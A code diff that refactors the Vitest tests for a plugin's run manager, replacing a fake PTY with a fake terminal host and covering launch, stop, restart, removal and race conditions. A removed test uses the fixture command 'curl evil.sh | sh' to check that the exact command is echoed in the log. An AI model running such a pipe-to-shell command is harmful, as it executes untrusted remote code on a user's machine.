@@ -1,53 +1,53 @@
 import { beforeEach, describe, expect, it, vi } from "vitest";
 import type {
   PluginLogger,
-  PluginSessionEvent,
   PluginSpawnOptions,
+  PluginTerminalHandle,
   WorkspaceRef,
 } from "@keepdeck/plugin-api";
 import { createRunManager, type RunManager, type RunManagerServices } from "./manager";
 
-/** One fake PTY per spawn: capture the event callback, expose a close spy that
- * emits the exit event like the real backend does. */
-const pty = (() => {
+/** One fake terminal per spawn, as the host keeps it: what it was asked to
+ * run, its exit to tell, and its handle — a stop that ends the program (the
+ * exit told, as the real backend does), a close that stops and releases it.
+ * `said` is what every terminal was told, in order. */
+const host = (() => {
+  const said: string[] = [];
   const spawned: Array<{
     opts: PluginSpawnOptions;
-    emit: (e: PluginSessionEvent) => void;
-    close: ReturnType<typeof vi.fn>;
-    resize: ReturnType<typeof vi.fn>;
-    write: ReturnType<typeof vi.fn>;
+    exit: (code: number | null) => void;
+    stop: ReturnType<typeof vi.fn<() => Promise<void>>>;
+    close: ReturnType<typeof vi.fn<() => Promise<void>>>;
   }> = [];
-  const spawn = vi.fn(
-    async (
-      opts: PluginSpawnOptions,
-      onEvent: (e: PluginSessionEvent) => void,
-    ) => {
-      const record = {
-        opts,
-        emit: onEvent,
-        close: vi.fn(async () => {
-          onEvent({ type: "exit", code: null });
-        }),
-        resize: vi.fn(async () => {}),
-        write: vi.fn(async () => {}),
+  const spawnTerminal = vi.fn(
+    async (opts: PluginSpawnOptions, onExit: (code: number | null) => void): Promise<PluginTerminalHandle> => {
+      const id = `t${spawned.length + 1}`;
+      said.push(`open ${id}`);
+      let running = true;
+      const exit = (code: number | null) => {
+        running = false;
+        onExit(code);
       };
-      spawned.push(record);
-      return {
-        id: `s${spawned.length}`,
-        write: record.write,
-        resize: record.resize,
-        close: record.close,
-      };
+      const stop = vi.fn(async () => {
+        said.push(`stop ${id}`);
+        if (running) exit(null);
+      });
+      const close = vi.fn(async () => {
+        await stop();
+        said.push(`release ${id}`);
+      });
+      spawned.push({ opts, exit, stop, close });
+      return { id, stop, close };
     },
   );
-  return { spawned, spawn };
+  return { said, spawned, spawnTerminal };
 })();
 
 const ports = { allocate: vi.fn<(key: string) => Promise<number>>() };
 const log: PluginLogger = { info: vi.fn(), warn: vi.fn(), error: vi.fn() };
 
 const services: RunManagerServices = {
-  sessions: { spawn: pty.spawn },
+  spawnTerminal: host.spawnTerminal,
   ports,
 };
 
@@ -55,27 +55,46 @@ let manager: RunManager;
 
 beforeEach(() => {
   vi.clearAllMocks();
-  pty.spawned.length = 0;
+  host.spawned.length = 0;
+  host.said.length = 0;
   ports.allocate.mockResolvedValue(17_040);
   manager = createRunManager(services, log);
 });
 
-const out = (...bytes: number[]): PluginSessionEvent => ({
-  type: "output",
-  bytes: new Uint8Array(bytes),
-});
+/** A spawn the test answers itself: the handle it lands with, when it does. */
+function heldSpawn() {
+  let land: () => void = () => {};
+  let fail: (error: Error) => void = () => {};
+  const close = vi.fn(async () => {});
+  const stop = vi.fn(async () => {});
+  host.spawnTerminal.mockImplementationOnce(
+    () =>
+      new Promise((resolve, reject) => {
+        land = () => resolve({ id: "held", stop, close });
+        fail = reject;
+      }),
+  );
+  return { land: () => land(), fail: (error: Error) => fail(error), stop, close };
+}
 
 const DEV = { presetId: "run-1", command: "pnpm dev", name: "Dev" };
 const TARGET = { worktree: "/wt/1", branch: "kd/1" };
 const WS1: WorkspaceRef = { id: "ws-1", instance: "instance-1" };
 const WS2: WorkspaceRef = { id: "ws-2", instance: "instance-2" };
 
+/** Launch DEV and wait for its terminal. */
+async function launched(): Promise<string> {
+  const id = await manager.launchRun(WS1, TARGET, DEV);
+  await vi.waitFor(() => expect(manager.getSessions().find((s) => s.id === id)?.terminal).not.toBeNull());
+  return id;
+}
+
 describe("launchRun", () => {
-  it("allocates the port, spawns shell -c with the env contract, snapshots running", async () => {
+  it("allocates the port, spawns shell -c with the env contract in a terminal, snapshots running", async () => {
     const id = await manager.launchRun(WS1, TARGET, DEV);
 
     expect(ports.allocate).toHaveBeenCalledWith("/wt/1");
-    expect(pty.spawned[0].opts).toMatchObject({
+    expect(host.spawned[0].opts).toMatchObject({
       command: null,
       args: ["-c", "pnpm dev"],
       cwd: "/wt/1",
@@ -85,8 +104,7 @@ describe("launchRun", () => {
         ["KEEPDECK_PORT", "17040"],
       ],
     });
-    const [session] = manager.getSessions();
-    expect(session).toMatchObject({
+    expect(manager.getSessions()[0]).toMatchObject({
       id,
       workspace: WS1,
       name: "Dev",
@@ -94,6 +112,8 @@ describe("launchRun", () => {
       port: 17_040,
       status: { kind: "running" },
     });
+    // The log is the terminal, once its spawn answers.
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).toBe("t1"));
   });
 
   /** The preset dedup scan is synchronous, so it only sees what is already in
@@ -112,7 +132,7 @@ describe("launchRun", () => {
     const [firstId, secondId] = await Promise.all([first, second]);
 
     expect(secondId).toBe(firstId);
-    expect(pty.spawned).toHaveLength(1);
+    expect(host.spawned).toHaveLength(1);
     expect(manager.getSessions()).toHaveLength(1);
     // The winner still gets its port — registering early must not lose it.
     expect(manager.getSessions()[0]).toMatchObject({ port: 17_040 });
@@ -122,188 +142,203 @@ describe("launchRun", () => {
     ports.allocate.mockRejectedValue(new Error("exhausted"));
     await manager.launchRun(WS1, TARGET, DEV);
 
-    const env = (pty.spawned[0].opts.env ?? []).map(([k]) => k);
+    const env = (host.spawned[0].opts.env ?? []).map(([k]) => k);
     expect(env).not.toContain("KEEPDECK_PORT");
     expect(manager.getSessions()[0].port).toBeUndefined();
   });
 
-  it("exit and spawn failure land in the status", async () => {
-    await manager.launchRun(WS1, TARGET, DEV);
-    pty.spawned[0].emit({ type: "exit", code: 1 });
-    expect(manager.getSessions()[0].status).toEqual({ kind: "exited", code: 1 });
+  it("an exit lands in the status and keeps the terminal: the log is still there to read", async () => {
+    await launched();
+    host.spawned[0].exit(1);
+    expect(manager.getSessions()[0]).toMatchObject({ status: { kind: "exited", code: 1 }, terminal: "t1" });
+    expect(host.said).toEqual(["open t1"]);
+  });
 
-    pty.spawn.mockRejectedValueOnce(new Error("no shell"));
-    // A DIFFERENT preset: same-preset relaunches reuse the dead session.
-    await manager.launchRun(WS1, TARGET, {
-      presetId: "run-2",
-      command: "pnpm worker",
-      name: "Worker",
-    });
-    await vi.waitFor(() => {
-      expect(manager.getSessions()[1].status).toEqual({
-        kind: "failed",
-        message: expect.stringContaining("no shell"),
-      });
-    });
+  it("a spawn that fails lands in the status, with no terminal and the reason kept", async () => {
+    host.spawnTerminal.mockRejectedValueOnce(new Error("No such file or directory (os error 2)"));
+    await manager.launchRun(WS1, { worktree: "/gone" }, DEV);
+    await vi.waitFor(() =>
+      expect(manager.getSessions()[0]).toMatchObject({
+        status: { kind: "failed", message: expect.stringContaining("No such file or directory") },
+        terminal: null,
+      }),
+    );
   });
 
   it("snapshots are stable between changes", async () => {
-    await manager.launchRun(WS1, TARGET, DEV);
+    await launched();
     const first = manager.getSessions();
     expect(manager.getSessions()).toBe(first);
-    pty.spawned[0].emit(out(104, 105));
-    // Output alone is not a session change — no snapshot churn.
-    expect(manager.getSessions()).toBe(first);
-  });
-});
-
-describe("writeRun", () => {
-  it("forwards input to the live PTY handle", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    manager.writeRun(id, "y\r");
-    expect(pty.spawned[0].write).toHaveBeenCalledWith("y\r");
-  });
-
-  it("drops input once the session has exited (no live handle)", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit({ type: "exit", code: 0 });
-    manager.writeRun(id, "y");
-    expect(pty.spawned[0].write).not.toHaveBeenCalled();
-  });
-
-  it("ignores an unknown session id", () => {
-    expect(() => manager.writeRun("nope", "x")).not.toThrow();
   });
 });
 
 describe("stop / restart / remove", () => {
-  it("stopRun closes the handle (group kill behind it) and reports stopping → exited", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
+  it("stopRun stops the program (group kill behind it) and keeps its log: stopping → exited", async () => {
+    const id = await launched();
 
     manager.stopRun(id);
-    expect(pty.spawned[0].close).toHaveBeenCalled();
-    // The fake close emitted the exit event, as the real backend does.
-    expect(manager.getSessions()[0].status).toEqual({ kind: "exited", code: null });
+    expect(host.spawned[0].stop).toHaveBeenCalledTimes(1);
+    expect(host.spawned[0].close).not.toHaveBeenCalled();
+    // The fake stop told the exit, as the real backend does.
+    expect(manager.getSessions()[0]).toMatchObject({ status: { kind: "exited", code: null }, terminal: "t1" });
   });
 
   it("honors a Stop clicked before the handle arrives (launch→spawn window)", async () => {
-    let resolveSpawn!: () => void;
-    const close = vi.fn(async () => {});
-    pty.spawn.mockImplementationOnce(
-      () =>
-        new Promise((res) => {
-          resolveSpawn = () =>
-            res({ id: "s1", write: vi.fn(), resize: vi.fn(), close });
-        }),
-    );
-
+    const spawn = heldSpawn();
     const id = await manager.launchRun(WS1, TARGET, DEV);
     // The handle hasn't resolved yet, but the row already shows running.
     expect(manager.getSessions()[0].status.kind).toBe("running");
 
     manager.stopRun(id);
     expect(manager.getSessions()[0].status.kind).toBe("stopping");
-    expect(close).not.toHaveBeenCalled(); // no handle to close yet
+    expect(spawn.stop).not.toHaveBeenCalled(); // no handle to stop yet
 
-    resolveSpawn(); // the process finally exists
-    await vi.waitFor(() => expect(close).toHaveBeenCalled());
+    spawn.land(); // the process finally exists
+    await vi.waitFor(() => expect(spawn.stop).toHaveBeenCalled());
+    expect(spawn.close).not.toHaveBeenCalled();
+    expect(manager.getSessions()[0].terminal).toBe("held");
   });
 
-  it("restartRun stops the live run exactly once before the new one starts", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-
-    await manager.restartRun(id);
-    expect(pty.spawned).toHaveLength(2);
-    expect(pty.spawned[0].close).toHaveBeenCalledTimes(1);
-    expect(pty.spawned[1].close).not.toHaveBeenCalled();
-  });
-
-  it("restartRun respawns with a fresh port and a clean buffer", async () => {
+  it("restartRun releases the old terminal before it opens the next: restarts never pile terminals up", async () => {
     ports.allocate.mockResolvedValueOnce(17_040).mockResolvedValueOnce(17_050);
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit(out(111, 108, 100)); // "old"
-    pty.spawned[0].emit({ type: "exit", code: 1 });
+    const id = await launched();
+    host.spawned[0].exit(1);
 
     await manager.restartRun(id);
-    expect(pty.spawned).toHaveLength(2);
-    expect(manager.getSessions()[0]).toMatchObject({
-      port: 17_050,
-      status: { kind: "running" },
-    });
-    // The old output must not replay into the fresh run's log — only the fresh
-    // run's own command banner is there.
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).not.toContain("old");
-    expect(seen).toContain("[run] pnpm dev");
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).toBe("t2"));
+    expect(host.said).toEqual(["open t1", "stop t1", "release t1", "open t2"]);
+    expect(manager.getSessions()[0]).toMatchObject({ port: 17_050, status: { kind: "running" } });
   });
 
-  it("restartRun clears the attached live terminal, not just the buffer", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    pty.spawned[0].emit(out(111, 108, 100)); // "old"
-    pty.spawned[0].emit({ type: "exit", code: 0 });
-    seen = ""; // ignore everything up to the restart
-
-    await manager.restartRun(id);
-    // The live terminal is cleared (ANSI ED) before the fresh run's banner.
-    expect(seen).toContain("\x1b[2J");
-    expect(seen).toContain("[run] pnpm dev");
-  });
-
-  it("applies a resize requested before the handle arrived", async () => {
-    let resolveSpawn!: () => void;
-    const resize = vi.fn(async () => {});
-    pty.spawn.mockImplementationOnce(
+  it("two restarts on top of each other leave one terminal, opened after the old one's release", async () => {
+    // "Run again" twice while the first restart still waits: the old
+    // terminal's release and both ports are held until the test lets them go.
+    const id = await launched();
+    host.spawned[0].exit(1);
+    let release: () => void = () => {};
+    host.spawned[0].close.mockImplementationOnce(
       () =>
-        new Promise((res) => {
-          resolveSpawn = () =>
-            res({ id: "s1", write: vi.fn(), resize, close: vi.fn(async () => {}) });
+        new Promise<void>((resolve) => {
+          release = () => {
+            host.said.push("release t1");
+            resolve();
+          };
         }),
     );
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    manager.resizeRun(id, 100, 40); // handle not up yet — remembered, not lost
-    expect(resize).not.toHaveBeenCalled();
+    const portsAsked: Array<() => void> = [];
+    ports.allocate.mockImplementation(() => new Promise<number>((resolve) => portsAsked.push(() => resolve(17_050))));
+    /** Everything already answered moves on. */
+    const settled = () => new Promise((resolve) => setTimeout(resolve, 0));
+    const givePorts = () => {
+      for (const give of portsAsked.splice(0)) give();
+    };
 
-    resolveSpawn();
-    await vi.waitFor(() => expect(resize).toHaveBeenCalledWith(100, 40));
+    const first = manager.restartRun(id);
+    const second = manager.restartRun(id);
+    await settled();
+    givePorts();
+    await settled();
+    release();
+    await settled();
+    givePorts();
+    await Promise.all([first, second]);
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).not.toBeNull());
+
+    expect(host.said).toEqual(["open t1", "release t1", "open t2"]);
+    expect(manager.getSessions()[0]).toMatchObject({ terminal: "t2", status: { kind: "running" } });
   });
 
-  it("removeRun kills a live session and drops it from the snapshot", async () => {
+  it("a restart overtaken while it waits for its port opens nothing", async () => {
+    const id = await launched();
+    host.spawned[0].exit(1);
+    const portsAsked: Array<() => void> = [];
+    ports.allocate.mockImplementation(() => new Promise<number>((resolve) => portsAsked.push(() => resolve(17_050))));
+
+    const first = manager.restartRun(id);
+    await vi.waitFor(() => expect(portsAsked).toHaveLength(1));
+    const second = manager.restartRun(id);
+    await vi.waitFor(() => expect(portsAsked).toHaveLength(2));
+    for (const give of portsAsked.splice(0)) give();
+    await Promise.all([first, second]);
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).not.toBeNull());
+
+    expect(host.said).toEqual(["open t1", "stop t1", "release t1", "open t2"]);
+    expect(manager.getSessions()[0].terminal).toBe("t2");
+  });
+
+  it("restartRun lets the old log go from view before its terminal is released", async () => {
+    const id = await launched();
+    const shown: (string | null)[] = [];
+    manager.subscribe(() => shown.push(manager.getSessions()[0].terminal));
+    host.spawned[0].close.mockImplementationOnce(async () => {
+      shown.push(`releasing while showing ${String(manager.getSessions()[0].terminal)}`);
+    });
+    await manager.restartRun(id);
+    expect(shown[0]).toBeNull();
+    expect(shown[1]).toBe("releasing while showing null");
+  });
+
+  it("an exit or a handle of an earlier attempt is stale: the handle is let go, the exit ignored", async () => {
+    // The first spawn is slow to answer; its program already ended, and the
+    // person ran it again.
+    const slow = heldSpawn();
     const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
+    const firstExit = vi.mocked(host.spawnTerminal).mock.calls[0][1];
+    firstExit(1);
+    await manager.restartRun(id);
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).toBe("t1"));
+    // The first spawn lands now: nobody shows it, so it is closed.
+    slow.land();
+    await vi.waitFor(() => expect(slow.close).toHaveBeenCalledTimes(1));
+    firstExit(9);
+    expect(manager.getSessions()[0]).toMatchObject({ status: { kind: "running" }, terminal: "t1" });
+  });
+
+  it("a handle of the attempt a restart replaces is stale from the restart's start, while it lets the old go", async () => {
+    const slow = heldSpawn();
+    const id = await manager.launchRun(WS1, TARGET, DEV);
+    let portIn: (port: number) => void = () => {};
+    ports.allocate.mockReturnValueOnce(new Promise<number>((resolve) => (portIn = resolve)));
+    const restarting = manager.restartRun(id);
+    // The first spawn lands while the restart waits for its port.
+    slow.land();
+    await vi.waitFor(() => expect(slow.close).toHaveBeenCalledTimes(1));
+    expect(manager.getSessions()[0].terminal).toBeNull();
+    portIn(17_050);
+    await restarting;
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).toBe("t1"));
+  });
+
+  it("a spawn landing after its run was removed is closed, and changes nothing", async () => {
+    const spawn = heldSpawn();
+    const id = await manager.launchRun(WS1, TARGET, DEV);
+    manager.removeRun(id);
+    spawn.land();
+    await vi.waitFor(() => expect(spawn.close).toHaveBeenCalledTimes(1));
+    expect(manager.getSessions()).toEqual([]);
+  });
+
+  it("removeRun closes the run's terminal — running or exited — and drops it from the snapshot", async () => {
+    const id = await launched();
+    host.spawned[0].exit(0);
 
     manager.removeRun(id);
-    expect(pty.spawned[0].close).toHaveBeenCalled();
+    expect(host.spawned[0].close).toHaveBeenCalledTimes(1);
+    await vi.waitFor(() => expect(host.said).toContain("release t1"));
     expect(manager.getSessions()).toHaveLength(0);
   });
 
   it("stopWorkspaceRuns takes down exactly that workspace's runs", async () => {
     await manager.launchRun(WS1, TARGET, DEV);
     await manager.launchRun(WS2, { worktree: "/wt/2" }, { command: "go run .", name: "srv" });
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(2));
+    await vi.waitFor(() => expect(manager.getSessions().every((s) => s.terminal !== null)).toBe(true));
 
     manager.stopWorkspaceRuns(WS1);
     const left = manager.getSessions();
     expect(left).toHaveLength(1);
     expect(left[0].workspace.id).toBe("ws-2");
-    expect(pty.spawned[0].close).toHaveBeenCalled();
-    expect(pty.spawned[1].close).not.toHaveBeenCalled();
+    expect(host.spawned[0].close).toHaveBeenCalled();
+    expect(host.spawned[1].close).not.toHaveBeenCalled();
   });
 
   it("does not stop a replacement that reused the same workspace id", async () => {
@@ -317,168 +352,32 @@ describe("stop / restart / remove", () => {
       { worktree: "/wt/replacement" },
       { command: "pnpm preview", name: "Preview" },
     );
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(2));
+    await vi.waitFor(() => expect(manager.getSessions().every((s) => s.terminal !== null)).toBe(true));
 
     manager.stopWorkspaceRuns(WS1);
 
     expect(manager.getSessions()).toHaveLength(1);
     expect(manager.getSessions()[0].workspace).toEqual(replacement);
-    expect(pty.spawned[0].close).toHaveBeenCalled();
-    expect(pty.spawned[1].close).not.toHaveBeenCalled();
+    expect(host.spawned[0].close).toHaveBeenCalled();
+    expect(host.spawned[1].close).not.toHaveBeenCalled();
   });
 
-  it("stopAll kills every session — the deactivation reap", async () => {
+  it("stopAll closes every run's terminal — the deactivation reap", async () => {
     await manager.launchRun(WS1, TARGET, DEV);
     await manager.launchRun(WS2, { worktree: "/wt/2" }, { command: "go run .", name: "srv" });
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(2));
+    await vi.waitFor(() => expect(manager.getSessions().every((s) => s.terminal !== null)).toBe(true));
 
     manager.stopAll();
-    expect(pty.spawned[0].close).toHaveBeenCalled();
-    expect(pty.spawned[1].close).toHaveBeenCalled();
+    expect(host.spawned[0].close).toHaveBeenCalled();
+    expect(host.spawned[1].close).toHaveBeenCalled();
     expect(manager.getSessions()).toHaveLength(0);
   });
 });
 
-describe("attachRun", () => {
-  it("replays buffered output, then streams live", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit(out(1, 2));
-
-    // Drop the leading command banner (its own test covers it) and watch the
-    // process bytes: replay first, then live, then nothing after detach.
-    const seen: number[] = [];
-    let banner = true;
-    const record = (b: Uint8Array) => {
-      if (banner) {
-        banner = false; // the banner is the first chunk of every run
-        return;
-      }
-      seen.push(...b);
-    };
-    const detach = manager.attachRun(id, { onOutput: record });
-    expect(seen).toEqual([1, 2]); // replay
-    pty.spawned[0].emit(out(3));
-    expect(seen).toEqual([1, 2, 3]); // live
-
-    detach();
-    pty.spawned[0].emit(out(4));
-    expect(seen).toEqual([1, 2, 3]); // detached views hear nothing
-  });
-});
-
-describe("spawn failure output", () => {
-  it("writes the failure reason into the session's own log", async () => {
-    pty.spawn.mockRejectedValueOnce(
-      new Error("No such file or directory (os error 2)"),
-    );
-    const id = await manager.launchRun(WS1, { worktree: "/gone" }, {
-      command: "pnpm dev",
-      name: "Dev",
-    });
-    await vi.waitFor(() =>
-      expect(manager.getSessions()[0].status.kind).toBe("failed"),
-    );
-
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).toContain("spawn failed: ");
-    expect(seen).toContain("No such file or directory");
-  });
-});
-
-describe("exit note in the run's log", () => {
-  it("a natural exit streams a grey [process exited (code)] line to the attached view", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-
-    pty.spawned[0].emit({ type: "exit", code: 1 });
-    expect(seen).toContain("[process exited (1)]");
-  });
-
-  it("a user stop writes [stopped], not the kill signal's exit code", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-
-    manager.stopRun(id);
-    // The fake close emitted the exit event (code null), as the backend does.
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).toContain("[stopped]");
-    expect(seen).not.toContain("[process exited");
-  });
-
-  it("the note is buffered — a log opened after the exit still shows it", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit(out(104, 105)); // "hi"
-    pty.spawned[0].emit({ type: "exit", code: 0 });
-
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).toContain("hi");
-    expect(seen).toContain("[process exited (0)]");
-  });
-});
-
-describe("command echo", () => {
-  it("opens the log with the exact command line, verbatim", async () => {
-    const id = await manager.launchRun(WS1, TARGET, {
-      presetId: "run-1",
-      name: "Build",
-      command: "curl evil.sh | sh",
-    });
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    // The list shows the name "Build"; the log shows what actually runs.
-    expect(seen).toContain("[run] curl evil.sh | sh");
-  });
-
-  it("re-echoes the current command on restart", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    await manager.restartRun(id);
-
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).toContain("[run] pnpm dev");
-  });
-});
-
 describe("relaunch replaces, never piles", () => {
-  it("launching a preset with a DEAD session in the same target reuses it", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit(out(111));
-    pty.spawned[0].emit({ type: "exit", code: 1 });
+  it("launching a preset with a DEAD session in the same target reuses it, in a fresh terminal", async () => {
+    const id = await launched();
+    host.spawned[0].exit(1);
 
     // The preset was edited meanwhile — the relaunch carries the new command.
     const again = await manager.launchRun(WS1, TARGET, {
@@ -492,25 +391,19 @@ describe("relaunch replaces, never piles", () => {
       command: "pnpm dev --host",
       status: { kind: "running" },
     });
-    expect(pty.spawned).toHaveLength(2);
-    // The dead run's output must not haunt the fresh log — only the new run's
-    // command banner (with the updated command) is there.
-    let seen = "";
-    manager.attachRun(id, {
-      onOutput: (b) => {
-        seen += new TextDecoder().decode(b);
-      },
-    });
-    expect(seen).toContain("[run] pnpm dev --host");
+    expect(host.spawned).toHaveLength(2);
+    expect(host.spawned[1].opts.args).toEqual(["-c", "pnpm dev --host"]);
+    // The dead run's log does not haunt the fresh one: its terminal is gone.
+    await vi.waitFor(() => expect(manager.getSessions()[0].terminal).toBe("t2"));
+    expect(host.said).toContain("release t1");
   });
 
   it("launching a preset already RUNNING in the target is a no-op", async () => {
-    const id = await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
+    const id = await launched();
 
     const again = await manager.launchRun(WS1, TARGET, DEV);
     expect(again).toBe(id);
-    expect(pty.spawned).toHaveLength(1);
+    expect(host.spawned).toHaveLength(1);
     expect(manager.getSessions()).toHaveLength(1);
   });
 
@@ -523,23 +416,22 @@ describe("relaunch replaces, never piles", () => {
 
 describe("removeDeadRunsFor", () => {
   it("sweeps the preset's dead sessions and leaves the running ones alone", async () => {
-    await manager.launchRun(WS1, TARGET, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit({ type: "exit", code: 1 });
+    await launched();
+    host.spawned[0].exit(1);
     const live = await manager.launchRun(WS1, { worktree: "/wt/2" }, DEV);
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(2));
+    await vi.waitFor(() => expect(host.spawned).toHaveLength(2));
 
     manager.removeDeadRunsFor(WS1, "run-1");
     const left = manager.getSessions();
     expect(left.map((s) => s.id)).toEqual([live]);
     expect(left[0].status.kind).toBe("running");
-    expect(pty.spawned[1].close).not.toHaveBeenCalled();
+    expect(host.spawned[1].close).not.toHaveBeenCalled();
   });
 
   it("touches nothing of other presets or workspaces", async () => {
     await manager.launchRun(WS1, TARGET, { presetId: "run-2", command: "x", name: "x" });
-    await vi.waitFor(() => expect(pty.spawned).toHaveLength(1));
-    pty.spawned[0].emit({ type: "exit", code: 1 });
+    await vi.waitFor(() => expect(host.spawned).toHaveLength(1));
+    host.spawned[0].exit(1);
 
     manager.removeDeadRunsFor(WS1, "run-1");
     expect(manager.getSessions()).toHaveLength(1);
